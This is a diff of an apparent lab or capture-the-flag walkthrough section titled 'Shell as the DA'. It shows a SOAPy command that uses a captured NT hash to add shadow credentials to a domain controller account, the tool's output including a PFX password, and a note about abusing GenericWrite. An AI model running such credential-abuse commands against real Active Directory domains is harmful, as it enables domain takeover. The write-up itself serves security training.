@@ -211,6 +211,8 @@ I now have the NT hash for this user
 
 # Shell as the DA
 
+![931](Pasted%20image%2020261208183703.png)
+
 ```python
 ❯❯❯ SOAPy millennium.corp/sully:@dc01.millennium.corp -nt '7824282ac1df535de6726dac2b68556e' --shadow-creds add --shadow-target 'DC01$'
 [*] Searching for target account: DC01$
@@ -232,4 +234,5 @@ I now have the NT hash for this user
 [+] PFX password: TeA5SdT3Y1O8hNkornMI
 ```
 
-Since the 
+Since i have GenericWrite i can do Shadow creds once again!
+
